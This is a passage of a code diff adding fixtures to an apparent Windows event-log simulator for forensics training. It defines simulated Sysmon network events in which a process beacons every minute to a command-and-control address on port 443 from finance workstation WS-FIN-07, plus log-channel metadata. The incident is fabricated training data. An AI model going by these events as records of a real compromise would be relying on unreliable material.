+                   cwd=r"C:\Users\a.karimova\Documents\\"),
+    *(sysmon_network(7728 + i, _D + t, image=UPD, pid=5212, proto="tcp", src_port=50140 + i, dst_ip=corp.C2_IP, dst_port=443)
+      for i, t in enumerate(("08:55:00.104Z", "08:56:00.233Z", "08:57:00.198Z", "08:58:00.260Z"))),
+)
+
+WS_FIN_07_LOGS = (
+    WinLog("Application", "Windows Logs", "Administrative", LOGS_DIR + r"\Application.evtx", 20480, 6212, "overwrite",
+           oldest="2026-10-02T06:11:40Z", records=18233),
+    WinLog("Security", "Windows Logs", "Administrative", LOGS_DIR + r"\Security.evtx", 20480, 20480, "overwrite",
+           oldest="2026-11-16T17:04:12Z", records=41862),
+    WinLog("Setup", "Windows Logs", "Operational", LOGS_DIR + r"\Setup.evtx", 1028, 68, "overwrite",
+           oldest="2026-09-14T10:02:55Z", records=41),
+    WinLog("System", "Windows Logs", "Administrative", LOGS_DIR + r"\System.evtx", 20480, 9348, "overwrite",
+           oldest="2026-09-14T10:02:55Z", records=18833),
+    WinLog("ForwardedEvents", "Windows Logs", "Operational", LOGS_DIR + r"\ForwardedEvents.evtx", 20480, 68, "overwrite"),
+    WinLog(PS_OPERATIONAL, "Applications and Services Logs", "Operational",
+           LOGS_DIR + r"\Microsoft-Windows-PowerShell%4Operational.evtx", 15360, 4100, "overwrite",
+           oldest="2026-10-20T05:40:02Z", records=2208),
+    WinLog(SYSMON_OPERATIONAL, "Applications and Services Logs", "Operational",
+           LOGS_DIR + r"\Microsoft-Windows-Sysmon%4Operational.evtx", 65536, 31200, "overwrite",
+           oldest="2026-11-09T12:15:30Z", records=61320),
+    WinLog(TASK_OPERATIONAL, "Applications and Services Logs", "Operational",
+           LOGS_DIR + r"\Microsoft-Windows-TaskScheduler%4Operational.evtx", 10240, 68, "overwrite", enabled=False),
+)
+
+WS_FIN_07 = EventSet(
+    computer=FQDN, utc_offset=240, tz_name="(UTC+04:00) Baku",
+    logs=WS_FIN_07_LOGS,
+    events=tuple(sorted(_SECURITY_EVENTS + _SYSTEM_EVENTS + _APPLICATION_EVENTS + _PS_EVENTS + _SYSMON_EVENTS,
+                        key=lambda e: e.time)),
+    note="WS-FIN-07 (Finance, a.karimova), 18.11.2026, 08:29–08:59 UTC aralığı. Log fayllarında daha çox hadisə var; "
+         "simulyator yalnız bu yarım saatı göstərir.",
+)
